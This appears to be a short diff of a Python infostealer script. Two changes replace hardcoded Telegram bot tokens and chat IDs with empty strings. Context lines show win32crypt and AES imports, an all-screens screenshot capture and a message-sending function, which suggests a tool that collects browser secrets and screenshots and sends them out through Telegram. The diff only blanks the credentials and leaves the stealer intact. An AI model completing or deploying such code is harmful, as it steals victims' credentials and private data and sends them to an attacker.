@@ -6,8 +6,8 @@ from Crypto.Cipher import AES
 import requests
 from win32 import win32crypt
 
-TELEGRAM_TOKEN1 = "9102351851:AAHjralsQtWO1hLGcht5VrIzPm9v7KX6BK4"
-CHAT_ID1 = "6580098396"
+TELEGRAM_TOKEN1 = ""
+CHAT_ID1 = ""
 MAX_FILE_SIZE = 45 * 1024 * 1024
 
 LOG = os.path.join(os.path.dirname(os.path.abspath(sys.argv[0])), "error.log")
@@ -256,8 +256,8 @@ def screenshot(out):
         ImageGrab.grab(all_screens=True).save(os.path.join(out, "screenshot.png"))
     except: pass
 
-TELEGRAM_TOKEN2 = "9102351851:AAHjralsQtWO1hLGcht5VrIzPm9v7KX6BK4"
-CHAT_ID2 = "6580098396"
+TELEGRAM_TOKEN2 = ""
+CHAT_ID2 = ""
 
 def send_msg(text):
     try:
